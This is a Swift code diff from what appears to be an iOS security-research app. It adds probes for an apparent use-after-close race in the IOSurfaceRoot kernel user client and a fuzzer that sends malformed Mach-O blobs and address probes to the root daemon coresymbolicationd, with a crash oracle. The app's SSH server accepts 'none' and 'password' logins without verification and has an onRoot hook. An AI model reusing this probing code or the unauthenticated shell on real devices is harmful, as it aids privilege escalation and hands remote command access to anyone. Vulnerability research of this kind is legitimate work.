+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return lines.joined(separator: "\n") + "\n  dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fRelease = dlsym(kit, "IOObjectRelease"),
+              let fAsync = dlsym(kit, "IOConnectCallAsyncMethod") else {
+            return lines.joined(separator: "\n") + "\n  required IOKit symbols missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to:
+            (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to:
+            (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let ioRelease = unsafeBitCast(fRelease, to: (@convention(c) (UInt32) -> Int32).self)
+        typealias AsyncFn = @convention(c) (UInt32, UInt32, UInt32,
+                                            UnsafeMutablePointer<UInt64>?, UInt32,
+                                            UnsafePointer<UInt64>?, UInt32,
+                                            UnsafeRawPointer?, Int,
+                                            UnsafeMutablePointer<UInt64>?, UnsafeMutablePointer<UInt32>?,
+                                            UnsafeMutableRawPointer?, UnsafeMutablePointer<Int>?) -> Int32
+        let callAsync = unsafeBitCast(fAsync, to: AsyncFn.self)
+
+        var wake: mach_port_t = 0
+        let allocKr = mach_port_allocate(mach_task_self_, MACH_PORT_RIGHT_RECEIVE, &wake)
+        guard allocKr == KERN_SUCCESS, wake != 0 else {
+            return lines.joined(separator: "\n") + String(format: "\n  mach port allocate failed 0x%08x\n", allocKr)
+        }
+        defer { _ = mach_port_destroy(mach_task_self_, wake) }
+        let insertKr = mach_port_insert_right(mach_task_self_, wake, wake,
+                                               mach_msg_type_name_t(MACH_MSG_TYPE_MAKE_SEND))
+        guard insertKr == KERN_SUCCESS else {
+            return lines.joined(separator: "\n") + String(format: "\n  mach send right failed 0x%08x\n", insertKr)
+        }
+
+        guard let dict = ioMatch("IOSurfaceRoot") else {
+            return lines.joined(separator: "\n") + "\n  IOSurfaceRoot matching failed\n"
+        }
+        let service = ioGet(0, dict as UnsafeMutableRawPointer?)
+        guard service != 0 else {
+            return lines.joined(separator: "\n") + "\n  IOSurfaceRoot not present\n"
+        }
+        defer { _ = ioRelease(service) }
+        var conn: UInt32 = 0
+        let openKr = ioOpen(service, mach_task_self_, 0, &conn)
+        guard openKr == KERN_SUCCESS, conn != 0 else {
+            return lines.joined(separator: "\n") + String(format: "\n  open failed 0x%08x\n", UInt32(bitPattern: openKr))
+        }
+
+        var input = [UInt64](repeating: 0, count: 3)
+        input[1] = UInt64(Date().timeIntervalSince1970.bitPattern) ^ 0x5350_4259_3137_0001
+        input[2] = input[1] ^ 0x8000_0000_0000_0000
+        var refs: [UInt64] = [input[2]]
+        let callKr: Int32 = input.withUnsafeBufferPointer { values in
+            refs.withUnsafeMutableBufferPointer { reference in
+                callAsync(conn, 17, wake, reference.baseAddress, 1,
+                          nil, 0, values.baseAddress, 24,
+                          nil, nil, nil, nil)
+            }
+        }
+        let closeKr = ioClose(conn)
+        lines.append(String(format: "  selector17 async=0x%08x close=0x%08x",
+                            UInt32(bitPattern: callKr), UInt32(bitPattern: closeKr)))
+
+        let props: [CFString: Any] = [
+            kIOSurfaceWidth: 64,
+            kIOSurfaceHeight: 64,
+            kIOSurfaceBytesPerElement: 4,
+            kIOSurfacePixelFormat: 0x42475241
+        ]
+        var created = 0
+        for _ in 0..<surfaceCount {
+            if let surface = IOSurfaceCreate(props as CFDictionary) {
+                created += 1
+                _ = IOSurfaceGetID(surface)
+            }
+        }
+
+        var messages = 0
+        var ids: [String] = []
+        let timeout = mach_msg_timeout_t(waitMs)
+        for _ in 0..<8 {
+            var buffer = [UInt8](repeating: 0, count: 0x1000)
+            let receiveKr: kern_return_t = buffer.withUnsafeMutableBytes { raw in
+                guard let header = raw.baseAddress?.assumingMemoryBound(to: mach_msg_header_t.self) else {
+                    return KERN_INVALID_ADDRESS
+                }
+                header.pointee.msgh_size = mach_msg_size_t(raw.count)
+                header.pointee.msgh_local_port = wake
+                header.pointee.msgh_bits = 0
+                return mach_msg(header,
+                                mach_msg_option_t(MACH_RCV_MSG) | mach_msg_option_t(MACH_RCV_TIMEOUT),
+                                0, mach_msg_size_t(raw.count), wake, timeout, 0)
+            }
+            guard receiveKr == KERN_SUCCESS else { break }
+            messages += 1
+            let msgID = buffer.withUnsafeBytes {
+                $0.loadUnaligned(fromByteOffset: 20, as: UInt32.self)
+            }
+            ids.append(String(format: "0x%08x", msgID))
+        }
+        lines.append("  surfaces created+dropped=\(created) post-close messages=\(messages)")
+        if !ids.isEmpty { lines.append("  message IDs: " + ids.joined(separator: " ")) }
+        let callOK = callKr == KERN_SUCCESS
+        let closeOK = closeKr == KERN_SUCCESS
+        if !callOK {
+            lines.append("  oracle: NOT_REACHED (selector17 async registration failed; no vulnerability conclusion)")
+        } else if !closeOK {
+            lines.append("  oracle: INCONCLUSIVE (connection close failed; lifecycle state is unknown)")
+        } else if messages > 0 {
+            lines.append("  oracle: ASYNC_MESSAGE_AFTER_CLOSE_RETURN (timing ambiguous; not a stale-node proof)")
+        } else {
+            lines.append("  oracle: INCONCLUSIVE_NO_POST_CLOSE_MESSAGE (bounded wait is not a negative)")
+        }
+        lines.append("  no kernel address/value interpretation performed")
+        return lines.joined(separator: "\n") + "\n"
+    }
+
     // MARK: - iosclirace (user-client lifecycle churn on IOSurfaceRoot)
     //
     // Why. STATUS 115: IOSurfaceRootUserClient's teardown virtual (vtable
@@ -7327,6 +10548,7 @@ final class BuiltinShell: ShellLike {
         var created = 0, looked = 0, lookMiss = 0
         var insOk = 0, insDup = 0, insErr = 0, insCalls = 0
         var insBadArg = 0, insNotReady = 0, insNotOpen = 0, insOther = 0
+        var otherCodeHistogram = [UInt32: Int]()
 
         guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
             return lines.joined(separator: "\n") + "\n  iosclirace: dlopen IOKit failed\n"
@@ -7456,6 +10678,7 @@ final class BuiltinShell: ShellLike {
                         DispatchQueue.global().async {
                             var ok = 0, dup = 0, err = 0, calls = 0
                             var badArg = 0, notReady = 0, notOpen = 0, other = 0
+                            var localOtherCodes = [UInt32: Int]()
                             while !stop.pointee {
                                 let key = base &+ UInt64(calls) &+ 1
                                 calls += 1
@@ -7467,7 +10690,11 @@ final class BuiltinShell: ShellLike {
                                 case 0xe00002c2: badArg += 1; err += 1
                                 case 0xe00002d8: notReady += 1; err += 1
                                 case 0xe00002bc: notOpen += 1; err += 1
-                                default:         other += 1; err += 1
+                                default:
+                                    other += 1
+                                    err += 1
+                                    let code = UInt32(bitPattern: rc)
+                                    localOtherCodes[code, default: 0] += 1
                                 }
                             }
                             lock.lock()
@@ -7475,6 +10702,9 @@ final class BuiltinShell: ShellLike {
                             insCalls += calls
                             insBadArg += badArg; insNotReady += notReady
                             insNotOpen += notOpen; insOther += other
+                            for (code, count) in localOtherCodes {
+                                otherCodeHistogram[code, default: 0] += count
+                            }
                             lock.unlock()
                             grp.leave()
                         }
@@ -7535,6 +10765,14 @@ final class BuiltinShell: ShellLike {
                          + " notReady(0xe00002d8)=\(insNotReady)"
                          + " notOpen(0xe00002bc)=\(insNotOpen)"
                          + " other=\(insOther)")
+            if !otherCodeHistogram.isEmpty {
+                let detail = otherCodeHistogram
+                    .sorted { lhs, rhs in lhs.value > rhs.value }
+                    .prefix(8)
+                    .map { String(format: "0x%08x=%d", $0.key, $0.value) }
+                    .joined(separator: " ")
+                lines.append("    other return codes: \(detail)")
+            }
             if insNotReady > 0 {
                 lines.append("    [!!] 0xe00002d8 = kIOReturnNotReady: the 27.2"
                              + " not-ready guard is PRESENT (unexpected on 24A446)")
@@ -8914,6 +12152,312 @@ final class BuiltinShell: ShellLike {
         }
     }
 
+    // MARK: - csymfuzz — fuzz coresymbolicationd (uid-0 Mach-O/symbol parser)
+    //
+    // coresymbolicationd is a uid-0 daemon that accepts unsigned XPC dictionaries
+    // from uid-501. All prior single-key probes returned `count = 0` (STATUS 96),
+    // meaning the daemon accepted but found nothing to symbolicate. This command
+    // drives a richer protocol-discovery + blob-fuzzing run:
+    //
+    //   Phase 1: systematically vary key shapes; look for `count > 0` (hit) or a
+    //            response that differs from the baseline `{ count = 0; }` dict.
+    //   Phase 2: send malformed Mach-O blobs with oversized length/count fields.
+    //   Phase 3: send real-address probes — our own ASLR slide + actual symbol
+    //            addresses — which should produce count > 0 if the protocol is pid+addrs.
+    //
+    // Crash oracle: service unreachable after the run = crash signal.
+    //
+    // Usage: csymfuzz [phase1|phase2|phase3|all]
+    private func cmdCSymFuzz(args: [String]) -> String {
+        let svc = "com.apple.coresymbolicationd"
+        let phase = args.first ?? "all"
+        // 'readlog' reads the step-debug log left by a phase4 crash.
+        if phase == "readlog" {
+            let p = "/tmp/csymfuzz_p4_debug.txt"
+            if let d = FileManager.default.contents(atPath: p),
+               let s = String(data: d, encoding: .utf8) {
+                return "csymfuzz readlog:\n\(s)\n"
+            }
+            return "csymfuzz readlog: no log at \(p)\n"
+        }
+        var out: [String] = ["csymfuzz: target=\(svc) phase=\(phase)"]
+
+        // Convenience: send one message and classify the full reply.
+        // Returns a summary line. Marks a reply as INTERESTING when the XPC
+        // `desc:` content is NOT the baseline `{ count = 0; }` reply.
+        func probe(_ label: String, _ pairs: [(String, String)]) -> String {
+            let reply = CMFdLeak.rawSend(service: svc, pairs: pairs, timeout: 4)
+            let full = reply.joined(separator: " | ")
+            // The `desc:` line contains the XPC-rendered reply dictionary.
+            let descLine = reply.first(where: { $0.contains("desc:") }) ?? ""
+            // Baseline response: "{ count = 0; }" — any deviation is interesting.
+            let isBaseline = descLine.contains("count = 0") || descLine.contains("count=0")
+            let isTimeout  = full.contains("timeout")
+            let isError    = full.contains("type=error")
+            // Anything other than a timeout, error, or baseline dict is worth noting.
+            let interesting = !isBaseline && !isTimeout && !isError
+            let crashed = !full.contains("type=")
+            var tag = ""
+            if crashed          { tag = "  *** NO REPLY (crash?) ***" }
+            else if interesting  { tag = "  *** INTERESTING ***" }
+            else if isTimeout   { tag = "  (timeout)" }
+            let summary = descLine.isEmpty ? (reply.last ?? "(no reply)") : descLine
+            return "  [\(label)] \(summary)\(tag)"
+        }
+
+        let ourPid = UInt64(getpid())
+        let ourExec = Bundle.main.executablePath ?? "/usr/sbin/notifyd"
+
+        // Phase 1: protocol discovery — varied key shapes.
+        if phase == "phase1" || phase == "all" {
+            out.append("\n--- Phase 1: protocol discovery ---")
+            let p1: [(String, [(String, String)])] = [
+                ("empty",           []),
+                ("pid-only",        [("pid", "\(ourPid)")]),
+                ("path-only",       [("path", ourExec)]),
+                ("pid+addresses",   [("pid",      "\(ourPid)"),
+                                     ("addresses","0x100000000,0x100004000")]),
+                ("pid+arch",        [("pid", "\(ourPid)"), ("arch", "arm64e")]),
+                ("type=symb+pid",   [("type", "symbolicate"), ("pid", "\(ourPid)")]),
+                ("type=symz+pid",   [("type", "symbolize"),   ("pid", "\(ourPid)")]),
+                ("op=symb+pid",     [("op",   "symbolicate"), ("pid", "\(ourPid)")]),
+                ("request+pid",     [("request","symbolicate"), ("pid", "\(ourPid)")]),
+                ("CSR_pid",         [("CSRemote_PID", "\(ourPid)")]),
+                ("CSR_pid+addr",    [("CSRemote_PID", "\(ourPid)"),
+                                     ("CSRemote_Addresses","0x100000000")]),
+                ("CSR_path",        [("CSRemote_Path", ourExec)]),
+                ("loadAddr+pid",    [("loadAddress","0x100000000"), ("pid","\(ourPid)")]),
+                ("image+addrs",     [("image", ourExec),
+                                     ("addresses","0x0,0x1000,0x2000")]),
+                ("name+pid",        [("name","main"), ("pid","\(ourPid)")]),
+                ("msgtype=1+pid",   [("messageType","1"), ("pid","\(ourPid)")]),
+                ("msgtype=2+pid",   [("messageType","2"), ("pid","\(ourPid)")]),
+                ("msgtype=3+pid",   [("messageType","3"), ("pid","\(ourPid)")]),
+                ("domain+key",      [("domain","com.apple.dt.Xcode"),
+                                     ("key","symbolicate")]),
+                ("bundle-uuid",     [("uuid", Bundle.main.bundleIdentifier ?? ""),
+                                     ("pid","\(ourPid)")]),
+                // Known-path system binaries — /usr/bin/ls exists on disk.
+                ("path=/usr/bin/ls",[("path","/usr/bin/ls")]),
+                ("path=ls+addrs",   [("path","/usr/bin/ls"),
+                                     ("addresses","0x0,0x1000,0x2000,0x4000")]),
+                // libSystem is the most likely symbolication target.
+                ("libSystem",       [("path","/usr/lib/libSystem.B.dylib"),
+                                     ("addresses","0x0,0x1000")]),
+                // Try "symbol" (singular) key.
+                ("symbol+pid",      [("symbol","main"), ("pid","\(ourPid)")]),
+                // Try numeric request types as strings.
+                ("reqtype=0",       [("requestType","0"), ("pid","\(ourPid)")]),
+                ("reqtype=1",       [("requestType","1"), ("pid","\(ourPid)")]),
+            ]
+            for (lbl, pairs) in p1 { out.append(probe(lbl, pairs)) }
+        }
+
+        // Phase 2: Mach-O blob fuzzing — oversized length/count fields.
+        if phase == "phase2" || phase == "all" {
+            out.append("\n--- Phase 2: Mach-O blob fuzzing ---")
+
+            // Build a minimal arm64 MH_EXECUTE header (32 bytes).
+            var macho = Data()
+            func u32le(_ v: UInt32) {
+                macho.append(contentsOf: [
+                    UInt8(v & 0xFF), UInt8((v >> 8) & 0xFF),
+                    UInt8((v >> 16) & 0xFF), UInt8((v >> 24) & 0xFF)])
+            }
+            u32le(0xfeedfacf); u32le(0x0100000c); u32le(0)
+            u32le(0x00000002); u32le(0); u32le(0); u32le(0x00200085); u32le(0)
+            let machoHex = macho.map { String(format: "%02x", $0) }.joined()
+
+            var machoOvf = Data(macho)
+            machoOvf[16] = 0xff; machoOvf[17] = 0xff  // ncmds = 0xffff
+            let machoOvfHex = machoOvf.map { String(format: "%02x", $0) }.joined()
+
+            var machoSzOvf = Data(macho)
+            machoSzOvf[20] = 0xff; machoSzOvf[21] = 0xff
+            machoSzOvf[22] = 0xff; machoSzOvf[23] = 0xff  // sizeofcmds = MAX
+            let machoSzHex = machoSzOvf.map { String(format: "%02x", $0) }.joined()
+
+            let bigHex = String(repeating: "41", count: 65536)
+
+            let p2: [(String, [(String, String)])] = [
+                ("binary=macho",      [("binary",    "data:\(machoHex)")]),
+                ("machHeader=macho",  [("machHeader","data:\(machoHex)")]),
+                ("mach_header+load",  [("mach_header","data:\(machoHex)"),
+                                       ("loadAddress","0x100000000")]),
+                ("binary=ncmds-ovf",  [("binary",    "data:\(machoOvfHex)"),
+                                       ("pid",       "\(ourPid)")]),
+                ("binary=size-ovf",   [("binary",    "data:\(machoSzHex)"),
+                                       ("pid",       "\(ourPid)")]),
+                ("binary=zeros",      [("binary",    "data:\(String(repeating:"00",count:32))")]),
+                ("binary=big",        [("binary",    "data:\(bigHex)"),
+                                       ("pid",       "\(ourPid)")]),
+                ("count=0xffff",      [("count",     "65535"), ("pid","\(ourPid)")]),
+                ("length=0xffffffff", [("length",    "4294967295"), ("pid","\(ourPid)")]),
+                ("naddrs=65535",      [("nAddresses","65535"), ("addresses","0x0"),
+                                       ("pid","\(ourPid)")]),
+            ]
+            for (lbl, pairs) in p2 { out.append(probe(lbl, pairs)) }
+        }
+
+        // Phase 3: real-address probes using our own ASLR slide.
+        // A valid pid+addresses request using real in-process addresses is the
+        // most likely shape to produce count > 0 from coresymbolicationd.
+        if phase == "phase3" || phase == "all" {
+            out.append("\n--- Phase 3: real-address probes ---")
+
+            // Get our actual load slide from dyld.
+            typealias SlideFunc = @convention(c) (UInt32) -> Int
+            let slideAddr: Int
+            if let lib = dlopen("/usr/lib/libSystem.B.dylib", RTLD_LAZY),
+               let sym = dlsym(lib, "_dyld_get_image_vmaddr_slide") {
+                let f = unsafeBitCast(sym, to: SlideFunc.self)
+                slideAddr = f(0)   // slide for image index 0 (the main executable)
+                dlclose(lib)
+            } else {
+                slideAddr = 0
+            }
+            let base: UInt64 = 0x100000000 &+ UInt64(bitPattern: Int64(slideAddr))
+            out.append("  our slide=0x\(String(slideAddr, radix: 16)) base=0x\(String(base, radix: 16))")
+
+            // Pick a few addresses near our load base.
+            let addrsStr = [base, base+0x1000, base+0x4000, base+0x8000]
+                .map { "0x\(String($0, radix: 16))" }.joined(separator: ",")
+
+            // Also try the address of a known C symbol in libSystem.
+            var libBase: UInt64 = 0
+            if let lib2 = dlopen("/usr/lib/libSystem.B.dylib", RTLD_LAZY),
+               let freeSym = dlsym(lib2, "free") {
+                // Align down to page — approximate start of libSystem text
+                let freeAddr = UInt64(UInt(bitPattern: freeSym))
+                libBase = freeAddr & ~0xFFFF
+                dlclose(lib2)
+            }
+            let libAddrsStr = [libBase, libBase+0x1000].map { "0x\(String($0, radix: 16))" }
+                .joined(separator: ",")
+
+            let p3: [(String, [(String, String)])] = [
+                ("pid+real-addrs",    [("pid","\(ourPid)"), ("addresses", addrsStr)]),
+                ("pid+base",          [("pid","\(ourPid)"), ("addresses","0x\(String(base,radix:16))")]),
+                ("path+real-addrs",   [("path", ourExec), ("addresses", addrsStr)]),
+                ("libSystem+addrs",   [("path","/usr/lib/libSystem.B.dylib"),
+                                       ("addresses", libAddrsStr)]),
+                ("libBase",           [("loadAddress","0x\(String(libBase,radix:16))"),
+                                       ("pid","\(ourPid)")]),
+                // Try "task" key with our own PID (coresymbolicationd may open
+                // the task port itself given a PID, different from a sent port).
+                ("task=pid",          [("task","\(ourPid)"), ("addresses", addrsStr)]),
+                // Try the POSIX exec path as the "image" source.
+                ("image=exec+addrs",  [("image", ourExec), ("addresses", addrsStr)]),
+                // Try "dylib" key (may be the in-process image key).
+                ("dylib+addrs",       [("dylib", ourExec), ("addresses", addrsStr)]),
+            ]
+            for (lbl, pairs) in p3 { out.append(probe(lbl, pairs)) }
+        }
+
+        // Phase 4: dladdr-guided real-address probe.
+        // Use dladdr on known symbols to get verified path + load base + symbol
+        // address, then send those to coresymbolicationd. This is the most
+        // protocol-correct probe shape: a real binary path, its actual ASLR base,
+        // and an address that IS a symbol in that image. If count > 0 we know the
+        // protocol key names and address format.
+        //
+        // NOTE: Sending mach_task_self_ via XPC to a privileged daemon is blocked
+        // by the iOS sandbox (SIGKILL). That approach is not used here.
+        if phase == "phase4" || phase == "all" {
+            out.append("\n--- Phase 4: dladdr-guided symbol probe ---")
+
+            let symNames = ["malloc", "free", "strlen", "open", "getpid"]
+            for symName in symNames {
+                let rtldDefault = UnsafeMutableRawPointer(bitPattern: -2)
+                guard let symAddr = symName.withCString({ dlsym(rtldDefault, $0) }) else {
+                    out.append("  dlsym(\(symName)): nil — skipping")
+                    continue
+                }
+                var dlInfo = Dl_info()
+                guard dladdr(symAddr, &dlInfo) != 0,
+                      let fname = dlInfo.dli_fname,
+                      let fbase = dlInfo.dli_fbase,
+                      let saddr = dlInfo.dli_saddr else {
+                    out.append("  dladdr(\(symName)): failed — skipping")
+                    continue
+                }
+                let fnameStr = String(cString: fname)
+                let fbaseU64 = UInt64(UInt(bitPattern: fbase))
+                let saddrU64 = UInt64(UInt(bitPattern: saddr))
+                let snameStr = dlInfo.dli_sname.map { String(cString: $0) } ?? symName
+                out.append("  dladdr: \(symName) @ 0x\(String(saddrU64,radix:16)) sname=\(snameStr)")
+                out.append("          file=\(fnameStr) base=0x\(String(fbaseU64,radix:16))")
+
+                // Try several key-name combinations for path/loadAddress/addresses.
+                let addrHex = "0x\(String(saddrU64, radix:16))"
+                let baseHex = "0x\(String(fbaseU64, radix:16))"
+                let keyVariants: [(String, [(String, String)])] = [
+                    ("path+loadAddress+addresses",
+                     [("path", fnameStr), ("loadAddress", baseHex), ("addresses", addrHex)]),
+                    ("image+loadAddress+addresses",
+                     [("image", fnameStr), ("loadAddress", baseHex), ("addresses", addrHex)]),
+                    ("path+loadAddress+addresses+pid",
+                     [("path", fnameStr), ("loadAddress", baseHex), ("addresses", addrHex),
+                      ("pid", "\(ourPid)")]),
+                    ("binary_path+slide+addresses",
+                     [("binary_path", fnameStr), ("slide", baseHex), ("addresses", addrHex)]),
+                ]
+                for (kname, pairs) in keyVariants {
+                    out.append(probe("  \(symName)/\(kname)", pairs))
+                }
+            }
+        }
+
+        // Phase M: minimal Mach port right test — xpc_mach_send_create only, no connection.
+        // Run as 'csymfuzz phaseM' to isolate xpc_mach_send_create availability.
+        if phase == "phaseM" {
+            out.append("\n--- Phase M: xpc_mach_send_create availability probe ---")
+            let rdM = UnsafeMutableRawPointer(bitPattern: -2)
+            if let pMS = dlsym(rdM, "xpc_mach_send_create") {
+                typealias MachSCreate2 = @convention(c) (mach_port_t, UInt64) -> OpaquePointer?
+                let machSC2 = unsafeBitCast(pMS, to: MachSCreate2.self)
+                out.append("  xpc_mach_send_create: found at \(String(format: "0x%016llx", UInt(bitPattern: pMS)))")
+                // Try with mach_task_self_ (send right to our own task port).
+                let portObj = machSC2(mach_task_self_, 19) // 19 = MACH_MSG_TYPE_COPY_SEND
+                if let portObj = portObj {
+                    out.append("  xpc_mach_send_create(task_self, 19): non-nil -> SUCCESS")
+                    // Get description of the resulting XPC object.
+                    if let pDesc2 = dlsym(rdM, "xpc_copy_description") {
+                        typealias CopyDesc2 = @convention(c) (OpaquePointer?) -> UnsafeMutablePointer<CChar>?
+                        let copyDesc2 = unsafeBitCast(pDesc2, to: CopyDesc2.self)
+                        if let d = copyDesc2(portObj) {
+                            out.append("  object desc: \(String(cString: d))")
+                            free(d)
+                        }
+                    }
+                    if let pRel2 = dlsym(rdM, "xpc_release") {
+                        typealias Void1b = @convention(c) (OpaquePointer?) -> Void
+                        unsafeBitCast(pRel2, to: Void1b.self)(portObj)
+                    }
+                } else {
+                    out.append("  xpc_mach_send_create(task_self, 19): nil — not available or not permitted")
+                }
+            } else {
+                out.append("  xpc_mach_send_create: NOT in dyld shared cache (not available on this OS)")
+            }
+        }
+
+        // Crash oracle: check service is still responding (send empty dict).
+        if phase != "phaseM" {
+            out.append("\n--- crash oracle ---")
+            let postReply = CMFdLeak.rawSend(service: svc, pairs: [], timeout: 4)
+            let postFull = postReply.joined(separator: " | ")
+            if postFull.contains("type=dictionary") {
+                out.append("service still responding (type=dictionary) — no crash")
+            } else if postFull.contains("timeout") {
+                out.append("*** SERVICE TIMED OUT after fuzz — possible crash / hang ***")
+            } else {
+                out.append("post-fuzz reply: \(postFull)")
+            }
+        }
+        return out.joined(separator: "\n") + "\n"
+    }
+
     private func cmdSysctl(args: [String]) -> String {
         guard let name = args.first else { return "sysctl: missing name\n" }
         var size = 0
@@ -9159,7 +12703,8 @@ private final class SSHSession: Identifiable {
     private func handle(_ payload: Data) -> Bool {
         var p = SSHBuffer(payload)
         do {
-            log("recv msg \(payload.first.map(Int.init) ?? -1)")
+            let first = payload.first.map(Int.init) ?? -1
+            log("recv msg \(first) (\(SSH.name(first)), \(payload.count) bytes)")
             switch Int(try p.u8()) {
             case SSH.disconnect:
                 cleanup()
@@ -9170,6 +12715,7 @@ private final class SSHSession: Identifiable {
 
             case SSH.serviceRequest:
                 let service = try p.text()
+                log("service request: \(service)")
                 var reply = SSHPacket()
                 reply.u8(UInt8(SSH.serviceAccept))
                 reply.str(service)
@@ -9177,12 +12723,14 @@ private final class SSHSession: Identifiable {
                 return true
 
             case SSH.userauthRequest:
-                _ = try p.text()                       // user name
+                let user = try p.text()
                 _ = try p.text()                       // service name
                 let method = try p.text()
                 // Honest debug auth: accept "none" and "password" without
                 // verification (the banner says so); anything else fails.
-                if method == "none" || method == "password" {
+                let accepted = (method == "none" || method == "password")
+                log("userauth: user=\"\(user)\" method=\"\(method)\" -> \(accepted ? "accept" : "reject")")
+                if accepted {
                     // Banner must arrive BEFORE success: once the client sees
                     // SUCCESS it switches to the connection-protocol dispatch
                     // table and no longer handles USERAUTH_BANNER (53).
@@ -9206,6 +12754,7 @@ private final class SSHSession: Identifiable {
             case SSH.newKeys:
                 // Switch to encrypted. Sequence numbers are NOT reset —
                 // OpenSSH continues counting across NEWKEYS.
+                log("NEWKEYS received — switching to encrypted transport")
                 phase = .encrypted
                 return true
 
@@ -9229,8 +12778,10 @@ private final class SSHSession: Identifiable {
                 guard try p.u32() == clientChannel else { return true }
                 let data = try p.string()
                 if let sh = shell, sh.isAlive {
+                    log("channel data \(data.count) bytes -> pty")
                     sh.write(data)
                 } else {
+                    log("channel data \(data.count) bytes -> buffered (no shell yet)")
                     pendingInput.append(data)
                 }
                 return true
@@ -9239,14 +12790,17 @@ private final class SSHSession: Identifiable {
                 guard try p.u32() == clientChannel else { return true }
                 let inc = Int(try p.u32())
                 sendWindow += inc
+                log("window adjust +\(inc) -> sendWindow=\(sendWindow)")
                 flushOutgoing()
                 return true
 
             case SSH.channelEof:
+                log("channel EOF — closing client stdin")
                 shell?.shutdownStdin()
                 return true
 
             case SSH.channelClose:
+                log("channel close — tearing the session down")
                 shell?.terminate()
                 var reply = SSHPacket()
                 reply.u8(UInt8(SSH.channelClose))
@@ -9459,6 +13013,7 @@ private final class SSHSession: Identifiable {
             return false
         }
         if type != "session" {
+            log("channel open request for \"\(type)\" — refusing (session only)")
             var fail = SSHPacket()
             fail.u8(UInt8(SSH.channelOpenFailure))
             fail.u32(chan)
@@ -9472,6 +13027,7 @@ private final class SSHSession: Identifiable {
         channelOpen = true
         channelClosed = false
         sendWindow = 2 * 1024 * 1024
+        log("channel open: type=\"\(type)\" channel=\(chan) window=\(sendWindow)")
 
         var reply = SSHPacket()
         reply.u8(UInt8(SSH.channelOpenConfirmation))
@@ -9500,17 +13056,22 @@ private final class SSHSession: Identifiable {
         }
         switch request {
         case "shell":
+            log("channel request: shell (wantReply=\(wantReply))")
             replySuccess(true)
             spawnShell(command: nil)
         case "exec":
             let data = try? p.string()
+            let cmd = data.flatMap { String(data: $0, encoding: .utf8) } ?? ""
+            log("channel request: exec \"\(cmd)\"")
             replySuccess(true)
-            spawnShell(command: data.flatMap { String(data: $0, encoding: .utf8) })
+            spawnShell(command: cmd.isEmpty ? nil : cmd)
         case "pty-req":
             // No PTY on iOS (no fork*()) — report failure; clients fall
             // back to no-pty mode.
+            log("channel request: pty-req — refusing (no PTY on iOS)")
             replySuccess(false)
         default:
+            log("channel request: \"\(request)\" — refusing (unsupported)")
             replySuccess(false)
         }
         return true
@@ -9916,6 +13477,13 @@ private final class SSHSession: Identifiable {
 
 public final class SSHServer: ObservableObject {
 
+    private enum Lifecycle {
+        case idle
+        case starting
+        case running
+        case failed
+    }
+
     @Published public private(set) var isRunning = false
     public let port: UInt16
 
@@ -9931,6 +13499,19 @@ public final class SSHServer: ObservableObject {
     private var sessions: [UUID: SSHSession] = [:]
     private var startCompletion: ((Bool) -> Void)?
     private var keepAliveActive = false
+    private var lifecycle: Lifecycle = .idle
+
+    /// Listener callbacks run on `queue`. Capture and clear the completion
+    /// there, then publish the result on the main queue; otherwise a fast UI
+    /// retry can race the lifecycle state handoff.
+    private func finishStart(_ ok: Bool) {
+        let completion = startCompletion
+        startCompletion = nil
+        DispatchQueue.main.async { [weak self] in
+            self?.isRunning = ok
+            completion?(ok)
+        }
+    }
 
     public init(port: UInt16 = 2222) {
         self.port = port
@@ -9939,10 +13520,17 @@ public final class SSHServer: ObservableObject {
     public func start(completion: @escaping (Bool) -> Void = { _ in }) {
         queue.async { [weak self] in
             guard let self = self else { return }
-            if self.listener != nil {
-                DispatchQueue.main.async { completion(self.isRunning) }
+            if self.lifecycle == .running || self.lifecycle == .starting {
+                let running = self.lifecycle == .running
+                DispatchQueue.main.async { completion(running) }
                 return
             }
+            // A failed NWListener cannot be restarted. Clear the old object
+            // before creating a fresh listener so a later app-foreground or
+            // manual start actually retries the bind.
+            self.listener?.cancel()
+            self.listener = nil
+            self.lifecycle = .starting
             self.startCompletion = completion
             do {
                 let listener = try NWListener(
@@ -9955,7 +13543,12 @@ public final class SSHServer: ObservableObject {
                                               log: { self.log?($0) })
                     self.sessions[session.id] = session
                     session.onEnd  = { [weak self] id in
-                        self?.sessions.removeValue(forKey: id)
+                        // SSHSession calls back on its private queue. Keep
+                        // the listener-owned table serialized here so
+                        // concurrent reconnects cannot race Dictionary.
+                        self?.queue.async {
+                            self?.sessions.removeValue(forKey: id)
+                        }
                     }
                     session.onHit  = self.onHit
                     session.onRoot = self.onRoot
@@ -9965,27 +13558,31 @@ public final class SSHServer: ObservableObject {
                     guard let self = self else { return }
                     switch state {
                     case .ready:
+                        self.lifecycle = .running
                         if !self.keepAliveActive {
                             self.keepAliveActive = true
                             BackgroundKeepAlive.start(reason: "ssh-server")
                         }
-                        DispatchQueue.main.async {
-                            self.isRunning = true
-                            self.startCompletion?(true)
-                            self.startCompletion = nil
-                        }
+                        self.finishStart(true)
                         self.log?("ssh: listening on port \(self.port)")
                     case .failed(let err):
+                        self.lifecycle = .failed
+                        self.listener = nil
                         if self.keepAliveActive {
                             self.keepAliveActive = false
                             BackgroundKeepAlive.stop()
                         }
-                        DispatchQueue.main.async {
-                            self.isRunning = false
-                            self.startCompletion?(false)
-                            self.startCompletion = nil
-                        }
+                        self.finishStart(false)
                         self.log?("ssh: listener failed: \(err)")
+                    case .cancelled:
+                        self.lifecycle = .idle
+                        self.listener = nil
+                        if self.keepAliveActive {
+                            self.keepAliveActive = false
+                            BackgroundKeepAlive.stop()
+                        }
+                        self.finishStart(false)
+                        self.log?("ssh: listener cancelled")
                     default:
                         break
                     }
